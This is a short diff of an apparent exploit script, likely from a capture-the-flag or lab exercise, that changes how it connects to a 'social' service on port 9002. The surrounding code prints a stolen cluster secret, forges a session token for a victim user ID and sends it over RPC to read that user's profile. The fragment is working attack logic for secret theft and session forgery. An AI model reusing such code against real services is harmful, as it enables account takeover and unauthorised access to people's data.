@@ -60,7 +60,7 @@ def main():
     print("[*] stolen cluster_secret: %s" % t.secret.decode())
 
     # 3+4) tunnel to SOCIAL, forge session for the victim, read profile
-    t.connect(_svc_ip(1, "social"), 9002)
+    t.connect("social", 9002)
     tok = ("%016x" % uid + "0" * 20).encode()          # forged v1 token
     resp = _rpc(t, 2, 7, struct.pack("<QQ36s", uid, uid, tok))
     about = resp[1:1 + 512].split(b"\x00")[0]
